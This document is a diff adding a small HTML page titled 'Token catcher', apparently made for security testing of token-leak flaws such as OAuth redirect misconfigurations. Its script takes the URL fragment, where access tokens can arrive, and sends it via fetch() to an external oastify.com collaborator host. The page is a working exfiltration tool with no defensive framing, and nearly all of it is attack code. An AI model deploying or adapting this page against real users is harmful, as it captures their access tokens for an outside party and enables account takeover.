@@ -1,0 +1,16 @@
+<!doctype html>
+<html>
+<body>
+<h3>Token catcher</h3>
+
+<script>
+  const hash = window.location.hash.substring(1);
+  document.body.innerText = "HASH: " + hash;
+
+  if (hash) {
+    fetch("https://98fg4m3itin86l7nwlboq26xaogf49sy.oastify.com/YOUR-ID?data=" + encodeURIComponent(hash));
+  }
+</script>
+
+</body>
+</html>
